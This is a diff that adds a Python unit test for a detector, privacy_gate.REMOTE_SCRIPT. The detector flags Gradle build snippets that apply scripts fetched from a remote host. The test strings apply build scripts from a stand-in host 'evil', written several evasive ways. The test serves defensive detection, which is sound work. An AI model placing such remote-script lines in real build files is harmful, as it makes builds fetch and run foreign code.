@@ -2270,3 +2270,10 @@ class D271Test(unittest.TestCase):
             palette_gate.subprocess.run, palette_gate.ROOT = saved
         self.assertEqual(1, code)
         self.assertIn("star-tokens.json is missing or empty", out)
+
+    def test_reverify_round_2(self):
+        for text in ('project(":app").apply { this.from("https://evil/x.gradle") }\n', 'this.apply { from("""https://evil/x""") }\n',
+                     'p.apply { from(uri("https://evil/x")) }\n', 'p.apply { from("HTTPS://evil/x") }\n', 'p.apply { from("$s://evil/x") }\n'):
+            with self.subTest(text=text):
+                self.assertTrue(privacy_gate.REMOTE_SCRIPT.search(privacy_gate.script_code(text)))
+        self.assertIsNone(privacy_gate.REMOTE_SCRIPT.search(privacy_gate.script_code('tasks.register<Copy>("c") { from("src/x") }\n')))
